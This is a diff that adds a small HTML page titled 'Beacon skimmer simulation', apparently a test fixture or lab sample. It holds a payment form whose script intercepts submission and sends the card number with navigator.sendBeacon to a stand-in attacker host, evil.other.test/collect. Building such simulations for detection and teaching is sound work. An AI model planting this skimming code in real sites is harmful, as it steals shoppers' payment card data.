@@ -1,0 +1,25 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Beacon skimmer simulation</title>
+  </head>
+  <body>
+    <form id="payment">
+      <label for="card">Card number</label>
+      <input id="card" name="card" autocomplete="cc-number" />
+      <button type="submit">Continue</button>
+    </form>
+    <script>
+      const form = document.querySelector("#payment");
+      form.addEventListener("submit", (event) => {
+        event.preventDefault();
+        navigator.sendBeacon(
+          "http://evil.other.test/collect",
+          new FormData(form),
+        );
+      });
+    </script>
+  </body>
+</html>
